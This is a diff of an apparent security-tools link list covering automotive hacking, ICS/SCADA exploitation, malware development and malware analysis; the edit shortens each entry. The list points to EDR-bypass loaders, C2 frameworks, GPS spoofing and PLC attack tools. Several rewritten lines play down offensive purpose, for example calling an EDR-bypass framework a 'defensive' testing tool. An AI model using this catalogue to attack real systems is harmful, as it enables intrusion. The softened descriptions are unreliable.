-- 🌐 **[AEVisionLab](https://github.com/yeoant/AEVisionLab)** - Comprehensive Automotive Ethernet test platform using commercial off-the-shelf ECUs that enables sniffing, interception, injection, and fuzzing of AE protocols including SOME/IP and PTP across realistic vehicle network topologies.
-- 📱 **[NetHunter CARsenal](https://www.kali.org/docs/nethunter/nethunter-carsenal/)** - Kali NetHunter's automotive security toolset for Android devices, bundling CAN interface configuration, VIN decoding, can-utils, Caring Caribou, ICSim/UDSim simulators, and Metasploit automotive modules.
-- 🧪 **[oCANada](https://xplorestaging.ieee.org/document/11054197)** - Generation-based CAN fuzzer that leverages DBC database files to craft syntactically correct messages for ECU fuzzing, incorporating state-of-the-art CAN reverse engineering techniques for black-box environments.
-- 💻 **[UnlockECU](https://github.com/jglim/UnlockECU)** - Free, open-source ECU seed-key unlocking tool designed to bypass security access mechanisms on automotive electronic control units for diagnostic and research purposes.
-- 📻 **[Flipper Zero (Unleashed 2.0 Firmware)](https://flipperzero.one/)** - Portable multi-tool with Sub-GHz RF capabilities that, when running Unleashed 2.0 firmware, supports rolling code exploitation and replay attacks against keyless entry systems across numerous vehicle manufacturers including Kia, Hyundai, Subaru, and PSA group models.
-- 🛰️ **[BladeRF / HackRF SDR](https://www.nuand.com/bladerf-2-0-micro/)** - Software Defined Radio platforms used for GNSS/GPS spoofing attacks against vehicle navigation systems, capable of generating counterfeit GPS signals that can force vehicles to a halt by mimicking signal loss conditions.
-- 🔵 **[BlueToolkit](https://github.com/tehseensagar/BlueToolkit-exploit)** - Extensible Bluetooth Classic vulnerability testing framework that catalogs known automotive Bluetooth vulnerabilities including BLURTooth, KNOB, and BLESA attacks affecting infotainment and telematics systems.
-- 🧰 **[ICSim (Instrument Cluster Simulator)](https://github.com/zombieCraig/ICSim)** - CAN bus simulator that emulates a vehicle instrument cluster for safe, legal testing of CAN injection, replay, and reverse engineering techniques without requiring physical vehicle access.
-- 📊 **[canbus-toolbox](https://github.com/hexsecs/awesome-automotive-security)** - Curated collection of automotive security resources, papers, and tools maintained by the security community, covering CAN bus analysis, ECU exploitation, and vehicle penetration testing methodologies.
-- 🎯 **[Project TEMPA v2](https://media.ccc.de/v/project-tempa-v2-getting-phon-e-key-again-with-tesla-s-phone-as-a-key-technology)** - Research toolkit and offensive tools for testing Tesla's Phone-as-a-Key BLE protocol, including VINTAG for recovering Vehicle Identification Numbers from BLE advertisements without pairing.
+- 🐍 **[CANToolz](https://github.com/eik00d/CANToolz)** - Modular CAN bus analysis, fuzzing, ECU discovery, and security testing framework.
+- 🦌 **[Caring Caribou](https://github.com/CaringCaribou/caringcaribou)** - CAN bus exploration tool for traffic analysis, fuzzing, and UDS service discovery.
+- 🛠️ **[can-utils](https://github.com/linux-can/can-utils)** - SocketCAN utilities for capturing, sending, fuzzing, and replaying CAN messages.
+- 📡 **[CANable / CANtact](https://canable.io/)** - USB-to-CAN adapters for Linux-based automotive security testing.
+- 🔧 **[HydraLink](https://www.crowdsupply.com/dissecto/hydralink)** - Automotive Ethernet adapter for packet analysis, bridging, and SOME/IP testing.
+- 🌐 **[AEVisionLab](https://github.com/yeoant/AEVisionLab)** - Automotive Ethernet platform for protocol sniffing, injection, and fuzzing.
+- 📱 **[NetHunter CARsenal](https://www.kali.org/docs/nethunter/nethunter-carsenal/)** - Kali NetHunter toolkit for automotive security research and CAN testing.
+- 🧪 **[oCANada](https://xplorestaging.ieee.org/document/11054197)** - DBC-based CAN fuzzer for testing ECU messages.
+- 💻 **[UnlockECU](https://github.com/jglim/UnlockECU)** - Open-source ECU seed-key security research tool.
+- 📻 **[Flipper Zero](https://flipperzero.one/)** - Portable Sub-GHz and NFC testing device for automotive security research.
+- 🛰️ **[BladeRF / HackRF SDR](https://www.nuand.com/bladerf-2-0-micro/)** - SDR platforms for GNSS and automotive RF security research.
+- 🔵 **[BlueToolkit](https://github.com/tehseensagar/BlueToolkit-exploit)** - Framework for testing Bluetooth security vulnerabilities.
+- 🧰 **[ICSim](https://github.com/zombieCraig/ICSim)** - CAN bus simulator for safe ECU and instrument cluster testing.
+- 📊 **[canbus-toolbox](https://github.com/hexsecs/awesome-automotive-security)** - Collection of automotive security tools, research, and resources.
+- 🎯 **[Project TEMPA v2](https://media.ccc.de/v/project-tempa-v2-getting-phon-e-key-again-with-tesla-s-phone-as-a-key-technology)** - Research tools for testing Tesla's Phone-as-a-Key BLE protocol.
 
 ---
 
 
 ## ICS/SCADA Security
 
-- 🏭 **[IndustrialXPL-Forge (IXF)](https://github.com/mrhenrike/IndustrialXPL-Forge)** - The world's largest OT/ICS/SCADA security assessment and exploitation framework, Python-first with 976+ modules covering 50+ vendors and 50 protocols, supporting the complete attack lifecycle (OSINT → Discovery → Fingerprint → Vulnerability Check → Exploit → Report) with MITRE ATT&CK for ICS 93% coverage.
-- 🗺️ **[GRASSMARLIN](https://github.com/nsacyber/GRASSMARLIN)** - NSA-released passive ICS/SCADA network situational awareness tool that safely discovers, inventories, and maps industrial control network topologies, supporting both logical and physical views with built-in fingerprint database and GeoIP capabilities for device identification and traffic analysis.
-- 🧪 **[PyPLCploit](https://dlnext.acm.org/doi/10.1145/3775042.3807881)** - Vendor-agnostic PLC exploitation and vulnerability discovery framework supporting cross-vendor PLC interaction (Delta, Allen-Bradley, Siemens) with validated physical process disruption capabilities on real CPS testbeds, contributing to CVE-2025-62578 disclosure.
-- 🔍 **[plcscan](https://github.com/meeas/plcscan)** - Tool for enumerating Siemens S7 PLCs, supporting device discovery via TCP/IP or LLC networks, serving as a foundational tool for ICS network asset identification.
-- 📡 **[OT/ICS Security Auditor](https://github.com/GarethMSheldon/IoT-Security-Audit-Tool)** - Python-based security assessment toolkit for OT/ICS/SCADA and IoT devices, featuring a dark amber GUI, 20+ industrial protocol probes (Modbus, S7comm, DNP3, IEC 60870-5-104, OPC UA, EtherNet/IP, BACnet/IP), concurrent scanning, risk scoring, and multi-format export with IEC 62443 and NIST SP 800-82 compliance.
-- 🧰 **[S7scan / s7-info](https://github.com/meeas/plcscan)** - Siemens S7 protocol-specific PLC information extraction tools for identifying PLC model, module information, and firmware version for deep fingerprinting of S7 devices.
-- 🎮 **[ModbusPal](https://esf.eurotech.com/v5.2.0/docs/modbus-application-in-kura-wires)** - Modbus slave simulator for creating virtual Modbus devices for security testing, protocol learning, and attack validation, supporting register and coil configuration with real-time interaction.
-- 🛡️ **[S.I.D.E. (SCADA Intrusion Detection Environment)](https://github.com/UmbertoDellaMonica/S.I.D.E.)** - Next-generation IDS designed for ICS/SCADA networks, monitoring SCADA devices, detecting network anomalies, and providing real-time alerts with support for Modbus/TCP, SNAP7, and OPC-UA protocols using rule matching, Z-Score, and machine learning-based detection.
-- 🔬 **[Protofire](https://github.com/ridpath/protofire)** - Modular OT/ICS protocol fuzzer with plugin support for Modbus/TCP, DNP3, S7comm, IEC 60870-5-104, and OPC UA, featuring PCAP replay, anomaly detection, and MITRE ICS ATT&CK mapping for red team experiments and industrial protocol research.
-- 📊 **[Zeek S7comm Plugin](https://repos.ecosyste.ms/topics/ics-security)** - Zeek network security monitoring platform's S7 protocol parsing plugin (maintained by AWS) for deep analysis and logging of S7 traffic.
-- 📋 **[ICS-Pentesting-Tools](https://repos.ecosyste.ms/topics/ics)** - Curated list of industrial control system security and penetration testing tools covering asset discovery, protocol analysis, exploitation, and reporting tools.
-- 🔑 **[ics-default-passwords](https://repos.ecosyste.ms/topics/ics)** - Industrial control system default password list covering factory credentials for mainstream ICS/SCADA vendor equipment for credential testing during penetration testing.
-- 📚 **[awesome-ics-writeups](https://repos.ecosyste.ms/topics/ics)** - ICS/SCADA security writeup collection featuring real-world penetration testing reports, vulnerability analyses, and attack case studies.
-- 🧪 **[ICS-TestBed-Framework](https://repos.ecosyste.ms/topics/ics)** - Industrial control security testbed framework for building reproducible ICS experimental environments and attack scenario simulations.
-- 🔧 **[sixnet-tools](https://repos.ecosyste.ms/topics/ics-security)** - Specialized exploitation tools for Sixnet RTUs for security assessment and vulnerability validation of industrial control devices.
-- 📡 **[s7comm_security_framework](https://github.com/ridpath/SCADA-OT-CheatSheet-Advanced-ICS-Hacking-Playbook/blob/main/tools/s7comm_security_framework/s7comm_exploit.py)** - Siemens S7comm security assessment framework supporting PLC information extraction, firmware version identification, program upload, and MITRE ATT&CK mapping.
-- 🔍 **[Shodan / Censys](https://pyxida.aueb.gr/server/api/core/bitstreams/e1c13860-502a-4ef6-b5a3-ded20368be05/content)** - Internet-connected ICS device OSINT search engines for discovering publicly exposed industrial control assets and conducting external reconnaissance.
-- 📦 **[Wireshark ICS Dissectors](https://pyxida.aueb.gr/server/api/core/bitstreams/e1c13860-502a-4ef6-b5a3-ded20368be05/content)** - Wireshark's built-in ICS protocol parsers (Modbus, DNP3, OPC UA, etc.) for deep packet analysis and protocol reverse engineering of industrial traffic.
-- ⚙️ **[Metasploit ICS Modules](https://pyxida.aueb.gr/server/api/core/bitstreams/e1c13860-502a-4ef6-b5a3-ded20368be05/content)** - Metasploit framework's ICS-specific exploitation modules, including Modbus clients and SCADA service exploits, for controlled security testing of industrial control systems.
-- 🧪 **[OpenPLC](https://github.com/thiagoralves/OpenPLC_v3)** - Open-source PLC runtime and simulator used for building low-cost OT security labs, enabling Modbus protocol attack practice and ladder logic visualization on commodity hardware.
-- 🧪 **[PyModbus](https://github.com/pymodbus/pymodbus)** - Python Modbus library used for simulating industrial environments and crafting custom protocol packets for ICS security testing and fuzzing.
-- 🏗️ **[GRFICSv3](https://github.com/Fortiphyd/GRFICSv3)** - Free and open-source OT security lab with realistic networking and 3D process simulation, featuring PLCs, HMIs, engineering workstations, Kali Linux attacker tools, MITRE Caldera, Suricata IDS, and optional Wazuh SIEM for comprehensive ICS security training.
-- 🔬 **[IoT Security Audit Tool](https://github.com/GarethMSheldon/IoT-Security-Audit-Tool)** - Python-based security assessment toolkit supporting 23+ industrial protocols with concurrent scanning, default credential testing on HTTP/HTTPS interfaces, and risk scoring aligned with IEC 62443 and NIST SP 800-82.
+- 🏭 [**IndustrialXPL-Forge (IXF)**](https://github.com/mrhenrike/IndustrialXPL-Forge?utm_source=chatgpt.com) - Python-based OT/ICS security framework with 976+ modules covering 50+ vendors and 50 protocols.
+- 🗺️ [**GRASSMARLIN**](https://github.com/nsacyber/GRASSMARLIN?utm_source=chatgpt.com) - NSA tool for passive ICS network discovery, asset inventory, and topology mapping.
+- 🧪 [**PyPLCploit**](https://dlnext.acm.org/doi/10.1145/3775042.3807881?utm_source=chatgpt.com) - Vendor-agnostic framework for PLC security research and vulnerability discovery.
+- 🔍 [**plcscan**](https://github.com/meeas/plcscan?utm_source=chatgpt.com) - Discovers and enumerates Siemens S7 PLC devices.
+- 📡 [**OT/ICS Security Auditor**](https://github.com/GarethMSheldon/IoT-Security-Audit-Tool?utm_source=chatgpt.com) - Industrial protocol scanner with risk scoring and security assessments.
+- 🧰 [**S7scan / s7-info**](https://github.com/meeas/plcscan?utm_source=chatgpt.com) - Extracts Siemens S7 PLC models, modules, and firmware details.
+- 🎮 [**ModbusPal**](https://esf.eurotech.com/v5.2.0/docs/modbus-application-in-kura-wires?utm_source=chatgpt.com) - Modbus slave simulator for protocol testing and lab environments.
+- 🛡️ [**S.I.D.E.**](https://github.com/UmbertoDellaMonica/S.I.D.E.?utm_source=chatgpt.com) - ICS/SCADA intrusion detection system with anomaly detection and real-time alerts.
+- 🔬 [**Protofire**](https://github.com/ridpath/protofire?utm_source=chatgpt.com) - Modular OT/ICS protocol fuzzer with PCAP replay and anomaly detection.
+- 📊 [**Zeek S7comm Plugin**](https://repos.ecosyste.ms/topics/ics-security?utm_source=chatgpt.com) - Analyzes and logs Siemens S7 network traffic.
+- 📋 [**ICS-Pentesting-Tools**](https://repos.ecosyste.ms/topics/ics?utm_source=chatgpt.com) - Curated collection of ICS security and penetration testing tools.
+- 🔑 [**ics-default-passwords**](https://repos.ecosyste.ms/topics/ics?utm_source=chatgpt.com) - Collection of default credentials for ICS/SCADA equipment.
+- 📚 [**awesome-ics-writeups**](https://repos.ecosyste.ms/topics/ics?utm_source=chatgpt.com) - ICS security research, penetration testing reports, and case studies.
+- 🧪 [**ICS-TestBed-Framework**](https://repos.ecosyste.ms/topics/ics?utm_source=chatgpt.com) - Framework for building ICS security labs and simulations.
+- 🔧 [**sixnet-tools**](https://repos.ecosyste.ms/topics/ics-security?utm_source=chatgpt.com) - Security assessment tools for Sixnet RTUs.
+- 📡 [**s7comm_security_framework**](https://github.com/ridpath/SCADA-OT-CheatSheet-Advanced-ICS-Hacking-Playbook/blob/main/tools/s7comm_security_framework/s7comm_exploit.py?utm_source=chatgpt.com) - Siemens S7comm security assessment and fingerprinting framework.
+- 🔍 [**Shodan / Censys**](https://pyxida.aueb.gr/server/api/core/bitstreams/e1c13860-502a-4ef6-b5a3-ded20368be05/content?utm_source=chatgpt.com) - Search engines for identifying publicly exposed ICS devices.
+- 📦 [**Wireshark ICS Dissectors**](https://pyxida.aueb.gr/server/api/core/bitstreams/e1c13860-502a-4ef6-b5a3-ded20368be05/content?utm_source=chatgpt.com) - Analyzes industrial protocols such as Modbus, DNP3, and OPC UA.
+- ⚙️ [**Metasploit ICS Modules**](https://pyxida.aueb.gr/server/api/core/bitstreams/e1c13860-502a-4ef6-b5a3-ded20368be05/content?utm_source=chatgpt.com) - ICS-specific modules for controlled security testing.
+- 🧪 [**OpenPLC**](https://github.com/thiagoralves/OpenPLC_v3?utm_source=chatgpt.com) - Open-source PLC runtime and simulator for building OT security labs.
+- 🧪 [**PyModbus**](https://github.com/pymodbus/pymodbus?utm_source=chatgpt.com) - Python library for Modbus communication, simulation, and protocol testing.
+- 🏗️ [**GRFICSv3**](https://github.com/Fortiphyd/GRFICSv3?utm_source=chatgpt.com) - Realistic OT security training lab with PLCs, HMIs, network simulation, and defensive tools.
+- 🔬 [**IoT Security Audit Tool**](https://github.com/GarethMSheldon/IoT-Security-Audit-Tool?utm_source=chatgpt.com) - Security auditing toolkit for industrial and IoT protocols with risk scoring.
 
 ---
 
@@ -794,153 +791,152 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ---
 
-
 ## Malware Development
 
-- 🔴 **[Coldfire](https://github.com/redcode-labs/Coldfire)** - Golang malware development library providing a rich set of functions for process manipulation, network operations, privilege checking, and evasion primitives, enabling rapid development of offensive tooling in Go.
-- 🐍 **[Rust for Malware Development](https://github.com/Whitecat18/Rust-for-Malware-Development)** - Repository focused on advanced Red Team techniques and offensive malware & ransomware written in Rust, covering shellcode runners, process injection, and evasion methods.
-- 📚 **[awesome-malware-development](https://github.com/rootkit-io/awesome-malware-development)** - Curated collection of the best resources for malware development, rootkits, implants, evasion, and red-team tooling, continuously updated with modern topics from 2025-2026.
-- 🧰 **[Donut](https://github.com/TheWover/donut)** - Position-independent shellcode generator and in-memory payload injector that converts executables, .NET assemblies, and scripts into encrypted shellcode for fileless execution.
-- 🦅 **[Sliver](https://github.com/BishopFox/sliver)** - Open-source cross-platform adversary emulation framework with implants supporting C2 over mTLS, WireGuard, HTTP(S), and DNS, featuring dynamic code generation, staged/stageless payloads, and in-memory .NET assembly execution.
-- 🐺 **[Havoc](https://github.com/HavocFramework/Havoc)** - Modern, malleable C2 framework with a beautiful GUI, designed for post-exploitation and red team operations with advanced evasion capabilities.
-- 🎯 **[ScareCrow](https://github.com/optiv/ScareCrow)** - Payload creation framework focused on EDR bypass, using code signing, AES encryption, and multiple execution techniques to evade modern endpoint detection.
-- 🦠 **[BYOB (Build Your Own Botnet)](https://github.com/malwaredllc/byob)** - Post-exploitation framework and C2 platform that generates cross-platform encrypted binaries with multi-stage delivery chains and reverse shell capabilities.
-- 🔧 **[OffensiveNim](https://github.com/byt3bl33d3r/OffensiveNim)** - Red teaming framework and post-exploitation toolkit in Nim, featuring API unhooking, direct syscalls, anti-debugging, and multiple shellcode injection techniques.
-- 🧬 **[SharpSploit](https://github.com/cobbr/SharpSploit)** - .NET post-exploitation library written in C# that highlights the attack surface of .NET and simplifies offensive .NET operations for red teamers.
-- 🎭 **[ScareCrow](https://github.com/Tylous/ScareCrow)** - Payload toolkit using suspended processes and direct syscalls for EDR evasion, generating loaders that execute payloads without touching disk.
-- 🧪 **[Phantom-Evasion](https://github.com/oddcod3/Phantom-Evasion)** - Security research framework for generating obfuscated payloads and automating post-exploitation tasks, with memory-resident execution, junk code injection, and payload encryption.
-- 🐍 **[Veil-Evasion](https://github.com/Veil-Framework/Veil-Evasion)** - Framework for generating custom executable files to test defensive systems, using template-based source injection and modular build systems for cross-platform payload generation.
-- 🧰 **[PEzor](https://github.com/phra/PEzor)** - Open-source packer for executable files designed to evade antivirus detection through obfuscation and encryption.
-- 🦀 **[RustRedOps](https://github.com/Whitecat18/Rust-for-Malware-Development)** - Advanced Red Team techniques and offensive malware repository focused on Rust, with 1,855+ stars as of 2025.
-- 🏗️ **[Tradecraft Garden](https://github.com/rasta-mouse/Tradecraft-Garden)** - Development environment by Raphael Mudge (Cobalt Strike creator) that simplifies shellcode and Position Independent Code (PIC) creation using C and Makefiles, with Crystal Palace linker for automatic API hashing.
-- 🐍 **[DarkArmour](https://github.com/bats3c/darkarmour)** - Windows antivirus evasion tool that stores and executes an encrypted Windows binary entirely from memory without writing to disk.
-- 🧬 **[Shhhloader](https://github.com/icyguider/Shhhloader)** - Shellcode loader that compiles a C++ stub performing multiple AV/EDR bypass techniques, with a Python builder for Linux-based cross-compilation.
-- 🎯 **[Inceptor](https://github.com/klezvirus/inceptor)** - Template-driven framework for AV and EDR evasion, providing modular templates for payload generation and obfuscation.
-- 🐺 **[Charlotte](https://github.com/9emin1/charlotte)** - Fully undetected C++ shellcode launcher designed to bypass security monitoring without triggering alerts.
-- 🧪 **[GadgetToJScript](https://github.com/med0x2e/GadgetToJScript)** - Generates .NET serialized gadgets that trigger .NET assembly load/execution when deserialized from JS/VBS/VBA scripts, enabling fileless execution.
-- 🔬 **[Pafish](https://github.com/a0rtega/pafish)** - Anti-analysis sandbox detector and virtualization environment tester that validates evasion methods against VM and sandbox detection.
-- 🦀 **[SysWhispers](https://github.com/jthuraisamy/SysWhispers)** - Syscall generator for evasion, enabling direct system calls to bypass user-mode hooks placed by EDR solutions.
-- 🐍 **[Obfusk8](https://github.com/x86byte/Obfusk8)** - Lightweight C++17 header-only obfuscation library for Windows binaries, providing compile-time obfuscation capabilities.
-- 🧰 **[ProtectMyTooling](https://github.com/mgeeky/ProtectMyTooling)** - Multi-packer wrapper that daisy-chains various packers, obfuscators, and other red-team-oriented weapons, with artifact watermarking, IOC collection, and PE backdooring capabilities.
-- 🐺 **[Killer](https://github.com/0xHossam/Killer)** - Highly simple tool designed to bypass AV/EDR security tools using various evasion techniques.
-- 🧪 **[BYOVD Research](https://github.com/BlackSnufkin/BYOVD)** - Bring Your Own Vulnerable Driver research repository with detection and reverse engineering methodology, covering CVE-2025-52915, CVE-2025-1055, CVE-2026-3609, and CVE-2026-8501.
-- 📚 **[Malware Development for Ethical Hackers](https://github.com/PacktPublishing/Malware-Development-for-Ethical-Hackers)** - Published by Packt, this repository contains comprehensive material for learning malware development from an ethical hacking perspective.
-- 🧪 **[maldev-for-dummies](https://github.com/chvancooten/maldev-for-dummies)** - Beginner-friendly malware workshop covering fundamentals of offensive tooling development.
-- 🔬 **[DarkWidow](https://github.com/reveng007/DarkWidow)** - Advanced payload with indirect dynamic syscalls, SSN sorting via modified TartarusGate approach, and remote process injection via APC Early Bird technique.
+- 🔴 [**Coldfire**](https://github.com/redcode-labs/Coldfire?utm_source=chatgpt.com) - Go library for security research and malware development.
+- 🐍 [**Rust for Malware Development**](https://github.com/Whitecat18/Rust-for-Malware-Development?utm_source=chatgpt.com) - Rust-based offensive security research and development.
+- 📚 [**Awesome Malware Development**](https://github.com/rootkit-io/awesome-malware-development?utm_source=chatgpt.com) - Curated malware development and security research resources.
+- 🧰 [**Donut**](https://github.com/TheWover/donut?utm_source=chatgpt.com) - Generates position-independent shellcode for security testing.
+- 🦅 [**Sliver**](https://github.com/BishopFox/sliver?utm_source=chatgpt.com) - Cross-platform adversary emulation framework.
+- 🐺 [**Havoc**](https://github.com/HavocFramework/Havoc?utm_source=chatgpt.com) - Open-source C2 framework for red team operations.
+- 🎯 [**ScareCrow**](https://github.com/optiv/ScareCrow?utm_source=chatgpt.com) - Payload generation framework for defensive security testing.
+- 🦠 [**BYOB**](https://github.com/malwaredllc/byob?utm_source=chatgpt.com) - Open-source post-exploitation research framework.
+- 🔧 [**OffensiveNim**](https://github.com/byt3bl33d3r/OffensiveNim?utm_source=chatgpt.com) - Nim-based offensive security research toolkit.
+- 🧬 [**SharpSploit**](https://github.com/cobbr/SharpSploit?utm_source=chatgpt.com) - C# library for .NET security research.
+- 🎭 [**ScareCrow (Tylous)**](https://github.com/Tylous/ScareCrow?utm_source=chatgpt.com) - Payload development framework for security testing.
+- 🧪 [**Phantom-Evasion**](https://github.com/oddcod3/Phantom-Evasion?utm_source=chatgpt.com) - Framework for studying payload obfuscation techniques.
+- 🐍 [**Veil-Evasion**](https://github.com/Veil-Framework/Veil-Evasion?utm_source=chatgpt.com) - Framework for testing antivirus detection capabilities.
+- 🧰 [**PEzor**](https://github.com/phra/PEzor?utm_source=chatgpt.com) - Executable packing and obfuscation framework.
+- 🦀 [**RustRedOps**](https://github.com/Whitecat18/Rust-for-Malware-Development?utm_source=chatgpt.com) - Rust-based red team development resources.
+- 🏗️ [**Tradecraft Garden**](https://github.com/rasta-mouse/Tradecraft-Garden?utm_source=chatgpt.com) - Development environment for shellcode and PIC research.
+- 🐍 [**DarkArmour**](https://github.com/bats3c/darkarmour?utm_source=chatgpt.com) - Windows binary protection and memory execution research tool.
+- 🧬 [**Shhhloader**](https://github.com/icyguider/Shhhloader?utm_source=chatgpt.com) - Shellcode loader research project.
+- 🎯 [**Inceptor**](https://github.com/klezvirus/inceptor?utm_source=chatgpt.com) - Template-driven payload development framework.
+- 🐺 [**Charlotte**](https://github.com/9emin1/charlotte?utm_source=chatgpt.com) - C++ shellcode launcher research project.
+- 🧪 [**GadgetToJScript**](https://github.com/med0x2e/GadgetToJScript?utm_source=chatgpt.com) - Research tool for .NET serialization and script execution.
+- 🔬 [**Pafish**](https://github.com/a0rtega/pafish?utm_source=chatgpt.com) - Tests sandbox and virtual machine detection capabilities.
+- 🦀 [**SysWhispers**](https://github.com/jthuraisamy/SysWhispers?utm_source=chatgpt.com) - Windows syscall research and generation tool.
+- 🐍 [**Obfusk8**](https://github.com/x86byte/Obfusk8?utm_source=chatgpt.com) - C++ library for binary obfuscation research.
+- 🧰 [**ProtectMyTooling**](https://github.com/mgeeky/ProtectMyTooling?utm_source=chatgpt.com) - Framework for analyzing executable packing and protection.
+- 🐺 [**Killer**](https://github.com/0xHossam/Killer?utm_source=chatgpt.com) - Windows security tool for AV/EDR testing.
+- 🧪 [**BYOVD Research**](https://github.com/BlackSnufkin/BYOVD?utm_source=chatgpt.com) - Research on vulnerable drivers and Windows kernel security.
+- 📚 [**Malware Development for Ethical Hackers**](https://github.com/PacktPublishing/Malware-Development-for-Ethical-Hackers?utm_source=chatgpt.com) - Educational resources for malware analysis and development.
+- 🧪 [**Maldev for Dummies**](https://github.com/chvancooten/maldev-for-dummies?utm_source=chatgpt.com) - Beginner-friendly workshop on malware development concepts.
+- 🔬 [**DarkWidow**](https://github.com/reveng007/DarkWidow?utm_source=chatgpt.com) - Windows security research project focused on process injection techniques.
 
 ---
 
 
 ## Malware Analysis
 
-- 🔬 **[CAPA](https://github.com/mandiant/capa)** - Mandiant's FLARE team's premier static analysis tool that identifies what a program can do by applying 800+ rules to binaries, mapping findings to MITRE ATT&CK, MAEC, and MBC frameworks in about 30 seconds without executing the sample. Supports PE, ELF, .NET, and shellcode, with JSON export for automation and integration with CAPA Web Explorer for visual rule inspection.
-- 🧪 **[Cuckoo Sandbox](https://github.com/cuckoosandbox/cuckoo)** - Open-source automated malware analysis system that executes samples in isolated virtual machines and captures process trees, API calls, network traffic, file drops, and registry modifications. Provides REST API for programmatic submission and JSON reports for programmatic analysis of behavioral indicators.
-- 🏗️ **[FLARE VM](https://github.com/mandiant/flare-vm)** - Windows-based security distribution designed for malware analysis, reverse engineering, and incident response, bundling hundreds of curated tools including x64dbg, OllyDbg, IDA Freeware, PEiD/DIE, Process Hacker, Volatility, Sysinternals Suite, and Wireshark. Installation requires a Windows 10/11 VM with 70+ GB disk space and takes approximately 4 hours.
-- 🐧 **[REMnux](https://remnux.org/)** - Linux toolkit for reverse-engineering and analyzing malicious software, providing a curated collection of free community-created tools in an Ubuntu-based distribution with Docker container support. Available as a virtual appliance or installable on existing systems, with AI-powered capabilities for automated tool execution.
-- 🧅 **[FlareVM MCP Server](https://github.com/zixuantemp/flarevm-mcp)** - Model Context Protocol server that enables AI agents (Claude Code, etc.) to drive an isolated, air-gapped FlareVM through 52 unified tools for static triage, dynamic detonation, unpacking, and debugging, keeping the malware confined to the VM. Features WinRM with NTLM encryption, hash verification of tools, and output sanitization to prevent sample strings from posing as instructions.
-- 📦 **[Detect It Easy (DIE)](https://github.com/horsicq/Detect-It-Easy)** - PE file analyzer with signature matching for identifying packers, compilers, and cryptors, essential for initial triage and unpacking strategy determination.
-- 🖥️ **[Process Monitor (Procmon)](https://learn.microsoft.com/en-us/sysinternals/downloads/procmon)** - Sysinternals tool that monitors real-time file system, registry, and process/thread activity, serving as a core dynamic analysis tool for observing malware behavior in sandbox environments.
-- 🕵️ **[Process Hacker](https://processhacker.sourceforge.io/)** - Advanced process viewer and memory editor for Windows, providing detailed inspection of running processes, threads, memory regions, and handles during malware analysis.
-- 🧰 **[Volatility](https://www.volatilityfoundation.org/)** - Advanced memory forensics framework for extracting artifacts from RAM dumps, including hidden processes, injected code, network connections, and encryption keys, critical for analyzing fileless malware and rootkits.
-- 🔍 **[PEStudio](https://www.winitor.com/)** - Static analysis tool for Windows executables that examines PE headers, imports, exports, strings, and indicators without executing the file, widely used for initial triage.
-- 🎯 **[Ghidra](https://ghidra-sre.org/)** - NSA's open-source software reverse engineering suite with decompiler, disassembler, graphing, and scripting capabilities, used for deep static analysis of malware binaries across architectures.
-- 🐛 **[x64dbg](https://x64dbg.com/)** - Open-source Windows debugger for x64 and x86 binaries, featuring a comprehensive plugin system and widely used for dynamic analysis and unpacking of obfuscated malware.
-- 🧪 **[YARA](https://virustotal.github.io/yara/)** - Pattern matching tool for malware identification and classification, enabling analysts to create rules based on textual and binary patterns to detect malware families and variants. Supports wildcards, case-insensitive strings, regular expressions, and hexadecimal patterns for flexible detection logic.
-- 🌐 **[Wireshark](https://www.wireshark.org/)** - Network protocol analyzer used during malware analysis to inspect C2 traffic, DNS queries, HTTP requests, and other network communications captured in sandbox environments.
-- 🧫 **[FakeNet-NG](https://github.com/mandiant/flare-fakenet-ng)** - Dynamic network analysis tool by Mandiant that simulates internet services to intercept and redirect malware C2 traffic, allowing analysis of network behavior without risking real infrastructure.
-- 📊 **[Any.run](https://any.run/)** - Interactive online sandbox with real-time analysis capabilities, allowing analysts to observe malware execution, interact with the environment, and capture behavioral indicators.
-- 🦅 **[Hybrid Analysis](https://www.hybrid-analysis.com/)** - Public sandbox powered by Falcon Sandbox, providing automated malware analysis with detailed behavioral reports.
-- 🐍 **[FLOSS](https://github.com/mandiant/flare-floss)** - Mandiant's FLARE Obfuscated String Solver that automatically extracts and deobfuscates strings from malware binaries, defeating common obfuscation techniques like stack strings and encrypted strings.
-- 📚 **[awesome-malware-analysis](https://github.com/brandonhimpfen/awesome-malware-analysis)** - Curated list of 400+ tools, resources, labs, and communities for analyzing, dissecting, and understanding malicious software, organized by category including static analysis, dynamic analysis, memory forensics, and threat intelligence.
-- 🧪 **[oletools](https://github.com/decalage2/oletools)** - Python tools for analyzing Microsoft OLE2 files including Office documents and MSI files, essential for analyzing malicious macros, embedded objects, and document-based malware.
+- 🔬 [**CAPA**](https://github.com/mandiant/capa?utm_source=chatgpt.com) - Identifies malware capabilities through static analysis.
+- 🧪 [**Cuckoo Sandbox**](https://github.com/cuckoosandbox/cuckoo?utm_source=chatgpt.com) - Automated malware analysis in isolated environments.
+- 🏗️ [**FLARE VM**](https://github.com/mandiant/flare-vm?utm_source=chatgpt.com) - Windows toolkit for malware analysis and reverse engineering.
+- 🐧 [**REMnux**](https://remnux.org/?utm_source=chatgpt.com) - Linux toolkit for malware analysis and incident response.
+- 🧅 [**FlareVM MCP Server**](https://github.com/zixuantemp/flarevm-mcp?utm_source=chatgpt.com) - Enables AI agents to interact with isolated malware analysis environments.
+- 📦 [**Detect It Easy (DIE)**](https://github.com/horsicq/Detect-It-Easy?utm_source=chatgpt.com) - Identifies executable file formats, packers, and compilers.
+- 🖥️ [**Process Monitor**](https://learn.microsoft.com/en-us/sysinternals/downloads/procmon?utm_source=chatgpt.com) - Monitors real-time Windows process, registry, and file activity.
+- 🕵️ [**Process Hacker**](https://processhacker.sourceforge.io/?utm_source=chatgpt.com) - Inspects Windows processes, memory, and system activity.
+- 🧰 [**Volatility**](https://www.volatilityfoundation.org/?utm_source=chatgpt.com) - Memory forensics framework for analyzing RAM dumps.
+- 🔍 [**PEStudio**](https://www.winitor.com/?utm_source=chatgpt.com) - Performs static analysis of Windows executable files.
+- 🎯 [**Ghidra**](https://ghidra-sre.org/?utm_source=chatgpt.com) - Reverse engineering suite for binary analysis and decompilation.
+- 🐛 [**x64dbg**](https://x64dbg.com/?utm_source=chatgpt.com) - Windows debugger for dynamic malware analysis.
+- 🧪 [**YARA**](https://virustotal.github.io/yara/?utm_source=chatgpt.com) - Detects and classifies malware using pattern-matching rules.
+- 🌐 [**Wireshark**](https://www.wireshark.org/?utm_source=chatgpt.com) - Analyzes network traffic and suspicious communications.
